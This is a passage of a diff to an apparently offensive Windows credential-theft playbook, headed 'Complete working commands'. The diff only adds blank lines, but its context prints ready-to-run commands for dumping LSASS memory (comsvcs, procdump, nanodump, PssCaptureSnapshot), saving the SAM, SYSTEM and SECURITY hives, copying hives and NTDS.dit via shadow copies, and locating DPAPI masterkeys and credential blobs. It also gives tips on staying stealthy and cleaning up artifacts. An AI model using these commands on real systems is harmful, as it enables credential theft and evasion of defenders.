@@ -33,6 +33,7 @@ LSASS is protected (`RunAsPPL`).
 ## Complete working commands
 
 ### LSASS dump
+
 ```cmd
 :: A) comsvcs LOLBin (loud but no external tool) — no spaces in the path
 for /f "tokens=2" %p in ('tasklist ^| findstr /i lsass') do set L=%p
@@ -44,6 +45,7 @@ procdump.exe -accepteula -ma lsass.exe C:\Windows\Tasks\d.dmp
 :: C) nanodump (BOF / standalone) — in-memory, invalid signature, syscall variants
 nanodump.x64.exe --write C:\Windows\Tasks\d.dmp --valid    :: or pipe out via C2 with --getpid
 ```
+
 ```powershell
 # D) PssCaptureSnapshot (stealthier) — dump from a process-snapshot CLONE of lsass
 #    (handle-dup -> PssCaptureSnapshot -> MiniDumpWriteDump on the clone), avoiding a direct
@@ -57,6 +59,7 @@ pypykatz lsa minidump d.dmp                      # pure python, off-host
 ```
 
 ### SAM / SYSTEM (local hashes)
+
 ```cmd
 :: With admin or SeBackupPrivilege
 reg save HKLM\SAM    C:\Windows\Tasks\sam
@@ -67,6 +70,7 @@ reg save HKLM\SECURITY C:\Windows\Tasks\sec      :: LSA secrets / cached creds
 ```
 
 ### VSS shadow copy (avoid locking live hives; also NTDS.dit on a DC)
+
 ```cmd
 vssadmin create shadow /for=C:
 copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM    C:\Windows\Tasks\sam
@@ -75,6 +79,7 @@ vssadmin delete shadows /for=C: /quiet           :: cleanup
 ```
 
 ### DPAPI (vault, browser, WiFi) — off-host decrypt
+
 ```cmd
 :: Locate masterkeys + credential blobs
 dir /s /b "%APPDATA%\Microsoft\Protect\*"                          :: masterkeys
@@ -144,6 +149,7 @@ reads of `\Microsoft\Protect\*` masterkeys and `\Credentials\*` blobs; 4672 SeDe
   blobs to minimize file-access telemetry. Clean up all dump/hive artifacts on exit.
 
 ## References
+
 - Deep Instinct — "LSASS Memory Dumps are Stealthier than Ever"; Elastic — PssCaptureSnapshot
   detection rules (2025 update)
 - Splunk Security Content — "Dump LSASS via comsvcs DLL"; SOC Investigation — LSASS dumping vs logs
